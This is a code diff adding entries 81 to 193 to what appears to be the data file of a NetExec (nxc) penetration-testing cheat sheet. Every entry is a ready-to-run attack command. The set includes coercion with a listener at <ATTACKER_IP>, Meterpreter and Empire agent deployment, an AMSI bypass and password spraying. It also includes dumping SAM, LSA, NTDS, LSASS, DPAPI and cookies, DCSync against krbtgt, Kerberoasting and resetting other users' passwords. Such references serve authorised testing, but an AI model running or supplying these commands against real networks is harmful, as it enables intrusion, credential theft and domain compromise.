+{id:81,n:"Coerce All Methods",cat:"General Commands",sub:"Vuln Scan",proto:"SMB",ph:"exploit",noise:"high",acc:"Network",cred:"None",purp:"Run all coerce methods",cmd:"nxc smb <TARGET> -u '' -p '' -M coerce_plus -o LISTENER=<ATTACKER_IP> ALWAYS=true"},
+{id:82,n:"Check PetitPotam",cat:"General Commands",sub:"Vuln Scan",proto:"SMB",ph:"recon",noise:"low",acc:"Network",cred:"None",purp:"PetitPotam check",cmd:"nxc smb <TARGET> -u '' -p '' -M coerce_plus -o METHOD=PetitPotam"},
+{id:83,n:"Check PrinterBug",cat:"General Commands",sub:"Vuln Scan",proto:"SMB",ph:"recon",noise:"low",acc:"Network",cred:"None",purp:"PrinterBug check",cmd:"nxc smb <TARGET> -u '' -p '' -M coerce_plus -o M=pr"},
+{id:84,n:"Check DFSCoerce",cat:"General Commands",sub:"Vuln Scan",proto:"SMB",ph:"recon",noise:"low",acc:"Network",cred:"None",purp:"DFSCoerce check",cmd:"nxc smb <TARGET> -u '' -p '' -M coerce_plus -o M=dfs"},
+{id:85,n:"SMB Host Discovery",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"recon",noise:"medium",acc:"Network",cred:"None",purp:"Discover live hosts",cmd:"nxc smb <TARGET>/24"},
+{id:86,n:"SMB Null Session",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"low",acc:"Network",cred:"None",purp:"Check null session",cmd:"nxc smb <TARGET> -u '' -p ''"},
+{id:87,n:"Shares Null Session",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"low",acc:"Network",cred:"None",purp:"Enum shares via null",cmd:"nxc smb <TARGET> -u '' -p '' --shares"},
+{id:88,n:"Pass Policy Null",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"low",acc:"Network",cred:"None",purp:"Get password policy",cmd:"nxc smb <TARGET> -u '' -p '' --pass-pol"},
+{id:89,n:"Users Null Session",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"low",acc:"Network",cred:"None",purp:"Enum users via null",cmd:"nxc smb <TARGET> -u '' -p '' --users"},
+{id:90,n:"Groups Null Session",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"low",acc:"Network",cred:"None",purp:"Enum groups via null",cmd:"nxc smb <TARGET> -u '' -p '' --groups"},
+{id:91,n:"Guest Login Check",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"low",acc:"Network",cred:"None",purp:"Check guest login",cmd:"nxc smb <TARGET> -u 'a' -p ''"},
+{id:92,n:"Shares Guest",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"low",acc:"Network",cred:"None",purp:"Enum shares via guest",cmd:"nxc smb <TARGET> -u 'a' -p '' --shares"},
+{id:93,n:"Gen Relay List",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"recon",noise:"medium",acc:"Network",cred:"None",purp:"Hosts without SMB signing",cmd:"nxc smb <TARGET>/24 --gen-relay-list <OUTPUT_FILE>"},
+{id:94,n:"Shares with Creds",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Enum shares with auth",cmd:"nxc smb <TARGET>/24 -u <USER> -p <PASS> --shares"},
+{id:95,n:"Filter READ/WRITE",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Filter R/W shares",cmd:"nxc smb <TARGET>/24 -u <USER> -p <PASS> --shares READ,WRITE"},
+{id:96,n:"Filter READ",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Filter readable shares",cmd:"nxc smb <TARGET>/24 -u <USER> -p <PASS> --shares READ"},
+{id:97,n:"Filter WRITE",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Filter writable shares",cmd:"nxc smb <TARGET>/24 -u <USER> -p <PASS> --shares WRITE"},
+{id:98,n:"Enum Disks",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Enumerate disks",cmd:"nxc smb <TARGET>/24 -u <USER> -p <PASS> --disks"},
+{id:99,n:"Reg Sessions",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Logged-on users via reg",cmd:"nxc smb <TARGET>/24 -u <USER> -p <PASS> --reg-sessions"},
+{id:100,n:"Domain Users",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"List domain users",cmd:"nxc smb <TARGET>/24 -u <USER> -p <PASS> --users"},
+{id:101,n:"Export Users",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Export users to file",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> --users-export <OUTPUT_FILE>"},
+{id:102,n:"RID Brute",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"high",acc:"Network",cred:"Password",purp:"Brute force RIDs",cmd:"nxc smb <TARGET>/24 -u <USER> -p <PASS> --rid-brute"},
+{id:103,n:"Local Groups",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Enumerate local groups",cmd:"nxc smb <TARGET>/24 -u <USER> -p <PASS> --local-group"},
+{id:104,n:"Pass Policy Auth",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Get password policy",cmd:"nxc smb <TARGET>/24 -u <USER> -p <PASS> --pass-pol"},
+{id:105,n:"SCCM Recon",cat:"SMB Protocol",sub:"Enumeration",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Enumerate SCCM",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M sccm-recon6"},
+{id:106,n:"SMB Domain Auth",cat:"SMB Protocol",sub:"Authentication",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Domain authentication",cmd:"nxc smb <TARGET>/24 -u <USER> -p <PASS>"},
+{id:107,n:"SMB LM:NT Hash",cat:"SMB Protocol",sub:"Authentication",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Hash",purp:"Auth with LM:NT hash",cmd:"nxc smb <TARGET>/24 -u <USER> -H '<LM_HASH>:<NT_HASH>'"},
+{id:108,n:"SMB NT Hash",cat:"SMB Protocol",sub:"Authentication",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Hash",purp:"Auth with NT hash only",cmd:"nxc smb <TARGET>/24 -u <USER> -H '<NT_HASH>'"},
+{id:109,n:"SMB Local Auth",cat:"SMB Protocol",sub:"Authentication",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Local account auth",cmd:"nxc smb <TARGET>/24 -u <USER> -p <PASS> --local-auth"},
+{id:110,n:"SMB Local Null",cat:"SMB Protocol",sub:"Authentication",proto:"SMB",ph:"enum",noise:"low",acc:"Network",cred:"None",purp:"Local null session",cmd:"nxc smb <TARGET>/24 -u '' -p '' --local-auth"},
+{id:111,n:"SMB Local PTH",cat:"SMB Protocol",sub:"Authentication",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Hash",purp:"Local pass-the-hash",cmd:"nxc smb <TARGET>/24 -u <USER> -H '<NT_HASH>' --local-auth"},
+{id:112,n:"SMB Spray Users",cat:"SMB Protocol",sub:"Password Spray",proto:"SMB",ph:"cred",noise:"high",acc:"Network",cred:"Password",purp:"Spray to multiple users",cmd:"nxc smb <TARGET> -u <USER1> <USER2> -p <PASS>"},
+{id:113,n:"SMB Spray Passes",cat:"SMB Protocol",sub:"Password Spray",proto:"SMB",ph:"cred",noise:"high",acc:"Network",cred:"Password",purp:"Try multiple passwords",cmd:"nxc smb <TARGET> -u <USER> -p <PASS1> <PASS2>"},
+{id:114,n:"SMB Spray File",cat:"SMB Protocol",sub:"Password Spray",proto:"SMB",ph:"cred",noise:"high",acc:"Network",cred:"Password",purp:"Spray from user file",cmd:"nxc smb <TARGET> -u <USERS_FILE> -p <PASS>"},
+{id:115,n:"SMB User=Pass",cat:"SMB Protocol",sub:"Password Spray",proto:"SMB",ph:"cred",noise:"medium",acc:"Network",cred:"Password",purp:"Check if user=password",cmd:"nxc smb <TARGET> -u <USERS_FILE> -p <USERS_FILE> --no-bruteforce --continue-on-success"},
+{id:116,n:"SMB Execute Cmd",cat:"SMB Protocol",sub:"Command Exec",proto:"SMB",ph:"exploit",noise:"high",acc:"Admin",cred:"Password",purp:"Execute command",cmd:"nxc smb <TARGET> -u Administrator -p <PASS> -x whoami"},
+{id:117,n:"SMB PowerShell",cat:"SMB Protocol",sub:"Command Exec",proto:"SMB",ph:"exploit",noise:"high",acc:"Admin",cred:"Password",purp:"Execute PowerShell",cmd:"nxc smb <TARGET> -u Administrator -p <PASS> -X '\$PSVersionTable'"},
+{id:118,n:"SMB AMSI Bypass",cat:"SMB Protocol",sub:"Command Exec",proto:"SMB",ph:"exploit",noise:"high",acc:"Admin",cred:"Password",purp:"PowerShell AMSI bypass",cmd:"nxc smb <TARGET> -u Administrator -p <PASS> -X '\$PSVersionTable' --amsi-bypass"},
+{id:119,n:"Deploy Empire",cat:"SMB Protocol",sub:"Command Exec",proto:"SMB",ph:"exploit",noise:"high",acc:"Admin",cred:"Password",purp:"Deploy Empire agent",cmd:"nxc <TARGET>/24 -u <USER> -p <PASS> -M empire_exec -o LISTENER=<LISTENER>"},
+{id:120,n:"Deploy Meterpreter",cat:"SMB Protocol",sub:"Command Exec",proto:"SMB",ph:"exploit",noise:"high",acc:"Admin",cred:"Password",purp:"Deploy Meterpreter",cmd:"nxc <TARGET>/24 -u <USER> -p <PASS> -M met_inject -o SRVHOST=<ATTACKER_IP> SRVPORT=<PORT>"},
+{id:121,n:"Spider Pattern",cat:"SMB Protocol",sub:"Spider",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Search share for pattern",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> --spider C$ --pattern txt"},
+{id:122,n:"Spider Plus",cat:"SMB Protocol",sub:"Spider",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"List all readable files",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M spider_plus"},
+{id:123,n:"Spider Download",cat:"SMB Protocol",sub:"Spider",proto:"SMB",ph:"enum",noise:"high",acc:"Network",cred:"Password",purp:"Download all files",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M spider_plus -o DOWNLOAD_FLAG=True"},
+{id:124,n:"SMB Upload File",cat:"SMB Protocol",sub:"File Ops",proto:"SMB",ph:"exploit",noise:"high",acc:"Network",cred:"Password",purp:"Upload file",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> --put-file <LOCAL_FILE> <REMOTE_PATH>"},
+{id:125,n:"SMB Download File",cat:"SMB Protocol",sub:"File Ops",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Download file",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> --get-file <REMOTE_PATH> <LOCAL_FILE>"},
+{id:126,n:"Dump SAM",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump local SAM",cmd:"nxc smb <TARGET>/24 -u <USER> -p <PASS> --sam"},
+{id:127,n:"Dump LSA",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump LSA secrets",cmd:"nxc smb <TARGET>/24 -u <USER> -p <PASS> --lsa"},
+{id:128,n:"Dump NTDS",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"DC Admin",cred:"Password",purp:"Dump NTDS.dit",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> --ntds"},
+{id:129,n:"NTDS Enabled Only",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"DC Admin",cred:"Password",purp:"Dump enabled users only",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> --ntds --enabled"},
+{id:130,n:"NTDS VSS",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"DC Admin",cred:"Password",purp:"Dump NTDS via VSS",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> --ntds vss"},
+{id:131,n:"NTDS User",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"DC Admin",cred:"Password",purp:"Dump specific user",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> --ntds --user Administrator"},
+{id:132,n:"NTDS ntdsutil",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"DC Admin",cred:"Password",purp:"Dump via ntdsutil",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M ntdsutil"},
+{id:133,n:"Lsassy Dump",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump LSASS with lsassy",cmd:"nxc smb <TARGET> -u administrator -p <PASS> -M lsassy"},
+{id:134,n:"Nanodump",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump LSASS with nanodump",cmd:"nxc smb <TARGET> -u administrator -p <PASS> -M nanodump"},
+{id:135,n:"Mimikatz",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump with Mimikatz",cmd:"nxc smb <TARGET> -u administrator -p <PASS> -M mimikatz"},
+{id:136,n:"DCSync",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"DC Admin",cred:"Password",purp:"DCSync attack",cmd:'nxc smb <TARGET> -u Administrator -p <PASS> -M mimikatz -o COMMAND=\'"lsadump::dcsync /domain:<DOMAIN> /user:krbtgt"\''},
+{id:137,n:"DPAPI Dump",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Extract DPAPI creds",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> --dpapi"},
+{id:138,n:"DPAPI Cookies",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"DPAPI with cookies",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> --dpapi cookies"},
+{id:139,n:"SCCM Creds",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump SCCM creds",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> --sccm"},
+{id:140,n:"Veeam Creds",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump Veeam creds",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M veeam"},
+{id:141,n:"WAM Dump",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Token Broker Cache",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M wam"},
+{id:142,n:"WiFi Passwords",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump WiFi passwords",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M wifi"},
+{id:143,n:"WinSCP Creds",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump WinSCP creds",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M winscp"},
+{id:144,n:"VNC Creds",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump VNC passwords",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M vnc"},
+{id:145,n:"mRemoteNG Creds",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump mRemoteNG creds",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M mremoteng"},
+{id:146,n:"RDCMan Creds",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump RDCMan creds",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M rdcman"},
+{id:147,n:"PuTTY Creds",cat:"SMB Protocol",sub:"Cred Dump",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump PuTTY creds",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M putty"},
+{id:148,n:"SMB LAPS",cat:"SMB Protocol",sub:"LAPS",proto:"SMB",ph:"enum",noise:"medium",acc:"Network",cred:"LAPS",purp:"Auth with LAPS password",cmd:"nxc smb <TARGET> -u <LAPS_USER> -p <PASS> --laps"},
+{id:149,n:"Check Spooler",cat:"SMB Protocol",sub:"Services",proto:"SMB",ph:"recon",noise:"low",acc:"Network",cred:"Password",purp:"Check Print Spooler",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M spooler"},
+{id:150,n:"Check WebDAV",cat:"SMB Protocol",sub:"Services",proto:"SMB",ph:"recon",noise:"low",acc:"Network",cred:"Password",purp:"Check WebDAV",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M webdav"},
+{id:151,n:"Teams Cookies",cat:"SMB Protocol",sub:"Services",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump Teams cookies",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M teams_localdb"},
+{id:152,n:"Logged-on Users",cat:"SMB Protocol",sub:"Impersonation",proto:"SMB",ph:"enum",noise:"medium",acc:"Admin",cred:"Password",purp:"List logged-on users",cmd:"nxc smb <TARGET> -u <ADMIN_USER> -p <PASS> --loggedon-users"},
+{id:153,n:"Interactive Sessions",cat:"SMB Protocol",sub:"Impersonation",proto:"SMB",ph:"enum",noise:"medium",acc:"Admin",cred:"Password",purp:"List RDP sessions",cmd:"nxc smb <TARGET> -u <ADMIN_USER> -p <PASS> --qwinsta"},
+{id:154,n:"Schtask as User",cat:"SMB Protocol",sub:"Impersonation",proto:"SMB",ph:"exploit",noise:"high",acc:"Admin",cred:"Password",purp:"Execute as logged-on user",cmd:"nxc smb <TARGET> -u <ADMIN_USER> -p <PASS> -M schtask_as -o USER=<TARGET_USER> CMD=<COMMAND>"},
+{id:155,n:"Change Own Pass",cat:"SMB Protocol",sub:"Password Change",proto:"SMB",ph:"post",noise:"high",acc:"Network",cred:"Password",purp:"Change own password",cmd:"nxc smb <TARGET> -u <USER> -p <OLD_PASS> -M change-password -o NEWPASS=<NEW_PASS>"},
+{id:156,n:"Change to Hash",cat:"SMB Protocol",sub:"Password Change",proto:"SMB",ph:"post",noise:"high",acc:"Network",cred:"Password",purp:"Set password to hash",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M change-password -o NEWNTHASH=<NT_HASH>"},
+{id:157,n:"Reset User Pass",cat:"SMB Protocol",sub:"Password Change",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Reset another user password",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M change-password -o USER=<TARGET_USER> NEWPASS=<NEW_PASS>"},
+{id:158,n:"Security Questions",cat:"SMB Protocol",sub:"Security Q",proto:"SMB",ph:"post",noise:"high",acc:"Admin",cred:"Password",purp:"Dump security questions",cmd:"nxc smb <TARGET> -u <USER> -p <PASS> -M security-questions"},
+{id:159,n:"LDAP Kerb Enum",cat:"LDAP Protocol",sub:"Authentication",proto:"LDAP",ph:"enum",noise:"medium",acc:"Network",cred:"None",purp:"Check accounts with Kerberos",cmd:"nxc ldap <TARGET>/24 -u <USERS_FILE> -p '' -k"},
+{id:160,n:"LDAP Basic Auth",cat:"LDAP Protocol",sub:"Authentication",proto:"LDAP",ph:"enum",noise:"medium",acc:"Network",cred:"Password",purp:"Basic LDAP auth",cmd:"nxc ldap <TARGET>/24 -u <USER> -p <PASS>"},
+{id:161,n:"LDAP Hash Auth",cat:"LDAP Protocol",sub:"Authentication",proto:"LDAP",ph:"enum",noise:"medium",acc:"Network",cred:"Hash",purp:"LDAP auth with hash",cmd:"nxc ldap <TARGET>/24 -u <USER> -H <NT_HASH>"},
+{id:162,n:"LDAP Enum Users",cat:"LDAP Protocol",sub:"Enumeration",proto:"LDAP",ph:"enum",noise:"medium",acc:"Domain",cred:"Password",purp:"Enumerate domain users",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --users"},
+{id:163,n:"LDAP Export Users",cat:"LDAP Protocol",sub:"Enumeration",proto:"LDAP",ph:"enum",noise:"medium",acc:"Domain",cred:"Password",purp:"Export users to file",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --users-export <OUTPUT_FILE>"},
+{id:164,n:"LDAP Active Users",cat:"LDAP Protocol",sub:"Enumeration",proto:"LDAP",ph:"enum",noise:"medium",acc:"Domain",cred:"Password",purp:"Enum active users only",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --active-users"},
+{id:165,n:"LDAP Enum Groups",cat:"LDAP Protocol",sub:"Enumeration",proto:"LDAP",ph:"enum",noise:"medium",acc:"Domain",cred:"Password",purp:"Enumerate domain groups",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --groups"},
+{id:166,n:"LDAP Group Members",cat:"LDAP Protocol",sub:"Enumeration",proto:"LDAP",ph:"enum",noise:"medium",acc:"Domain",cred:"Password",purp:"Enum group members",cmd:'nxc ldap <TARGET> -u <USER> -p <PASS> --groups "Domain Admins"'},
+{id:167,n:"ASREPRoast Unauth",cat:"LDAP Protocol",sub:"ASREPRoast",proto:"LDAP",ph:"cred",noise:"medium",acc:"Network",cred:"None",purp:"ASREPRoast without creds",cmd:"nxc ldap <TARGET> -u <USER> -p '' --asreproast <OUTPUT_FILE>"},
+{id:168,n:"ASREPRoast Users",cat:"LDAP Protocol",sub:"ASREPRoast",proto:"LDAP",ph:"cred",noise:"medium",acc:"Network",cred:"None",purp:"ASREPRoast multiple users",cmd:"nxc ldap <TARGET> -u <USERS_FILE> -p '' --asreproast <OUTPUT_FILE>"},
+{id:169,n:"ASREPRoast Auth",cat:"LDAP Protocol",sub:"ASREPRoast",proto:"LDAP",ph:"cred",noise:"medium",acc:"Domain",cred:"Password",purp:"ASREPRoast with creds",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --asreproast <OUTPUT_FILE>"},
+{id:170,n:"ASREPRoast KDC",cat:"LDAP Protocol",sub:"ASREPRoast",proto:"LDAP",ph:"cred",noise:"medium",acc:"Domain",cred:"Password",purp:"ASREPRoast with KDC",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --asreproast <OUTPUT_FILE> --kdcHost <DOMAIN>"},
+{id:171,n:"Get Domain SID",cat:"LDAP Protocol",sub:"Domain SID",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"Retrieve domain SID",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> -k --get-sid"},
+{id:172,n:"Simple LDAP Query",cat:"LDAP Protocol",sub:"LDAP Query",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"Execute LDAP query",cmd:'nxc ldap <TARGET> -u <USER> -p <PASS> --query "(sAMAccountName=Administrator)" ""'},
+{id:173,n:"LDAP Query Attrs",cat:"LDAP Protocol",sub:"LDAP Query",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"Query with attributes",cmd:'nxc ldap <TARGET> -u <USER> -p <PASS> --query "(sAMAccountName=Administrator)" "sAMAccountName pwdLastSet"'},
+{id:174,n:"Kerberoasting",cat:"LDAP Protocol",sub:"Kerberoasting",proto:"LDAP",ph:"cred",noise:"medium",acc:"Domain",cred:"Password",purp:"Kerberoast with creds",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --kerberoasting <OUTPUT_FILE>"},
+{id:175,n:"Kerberoast ASREP",cat:"LDAP Protocol",sub:"Kerberoasting",proto:"LDAP",ph:"cred",noise:"medium",acc:"Network",cred:"None",purp:"Kerberoast via ASREP",cmd:"nxc ldap <TARGET> -u <USER> -p '' --no-preauth-targets <OUTPUT_LIST> --kerberoasting <OUTPUT_FILE>"},
+{id:176,n:"Find Delegations",cat:"LDAP Protocol",sub:"Delegation",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"Find all delegations",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --find-delegation"},
+{id:177,n:"Unconstrained Deleg",cat:"LDAP Protocol",sub:"Delegation",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"Find unconstrained deleg",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --trusted-for-delegation"},
+{id:178,n:"Admin Count",cat:"LDAP Protocol",sub:"Admin Count",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"Find adminCount=1",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --admin-count"},
+{id:179,n:"Admin Query",cat:"LDAP Protocol",sub:"Admin Count",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"Query admin accounts",cmd:'nxc ldap <TARGET> -u <USER> -p <PASS> --query "(adminCount=1)" "sAMAccountName"'},
+{id:180,n:"Check MAQ",cat:"LDAP Protocol",sub:"MAQ",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"Machine Account Quota",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> -M maq"},
+{id:181,n:"Desc Passwords",cat:"LDAP Protocol",sub:"Descriptions",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"Passwords in descriptions",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> -M get-desc-users"},
+{id:182,n:"gMSA Dump",cat:"LDAP Protocol",sub:"gMSA",proto:"LDAP",ph:"post",noise:"medium",acc:"Domain",cred:"Password",purp:"Extract gMSA passwords",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --gmsa"},
+{id:183,n:"gMSA Convert",cat:"LDAP Protocol",sub:"gMSA",proto:"LDAP",ph:"post",noise:"low",acc:"Domain",cred:"Password",purp:"Convert gMSA ID",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --gmsa-convert-id <GMSA_ID>"},
+{id:184,n:"gMSA Decrypt",cat:"LDAP Protocol",sub:"gMSA",proto:"LDAP",ph:"post",noise:"low",acc:"Domain",cred:"Password",purp:"Decrypt gMSA LSA",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> --gmsa-decrypt-lsa '<LSA_SECRET>'"},
+{id:185,n:"ADCS PKI Servers",cat:"LDAP Protocol",sub:"ADCS",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"List PKI servers",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> -M adcs"},
+{id:186,n:"ADCS Certificates",cat:"LDAP Protocol",sub:"ADCS",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"List certificates",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> -M adcs -o SERVER=<CA_SERVER>"},
+{id:187,n:"Get Network Info",cat:"LDAP Protocol",sub:"Network",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"Extract subnet info",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> -M get-network"},
+{id:188,n:"Get Hosts Only",cat:"LDAP Protocol",sub:"Network",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"Extract hosts only",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> -M get-network -o ONLY_HOSTS=true"},
+{id:189,n:"Get All Network",cat:"LDAP Protocol",sub:"Network",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Password",purp:"All network info",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> -M get-network -o ALL=true"},
+{id:190,n:"LDAP Signing Check",cat:"LDAP Protocol",sub:"LDAP Signing",proto:"LDAP",ph:"recon",noise:"low",acc:"Domain",cred:"Password",purp:"Check LDAP signing",cmd:"nxc ldap <TARGET> -u <USER> -p <PASS> -M ldap-checker"},
+{id:191,n:"DACL Read",cat:"LDAP Protocol",sub:"DACL",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Ticket",purp:"Read DACLs for user",cmd:"nxc ldap <TARGET> -k --kdcHost <KDC> -M daclread -o TARGET=Administrator ACTION=read"},
+{id:192,n:"DACL Principal",cat:"LDAP Protocol",sub:"DACL",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Ticket",purp:"Filter by principal",cmd:"nxc ldap <TARGET> -k --kdcHost <KDC> -M daclread -o TARGET=Administrator ACTION=read PRINCIPAL=<USER>"},
+{id:193,n:"Find DCSync Rights",cat:"LDAP Protocol",sub:"DACL",proto:"LDAP",ph:"enum",noise:"low",acc:"Domain",cred:"Ticket",purp:"Find DCSync rights",cmd:'nxc ldap <TARGET> -k --kdcHost <KDC> -M daclread -o TARGET_DN="DC=<DOMAIN>,DC=LOCAL" ACTION=read RIGHTS=DCSync'},
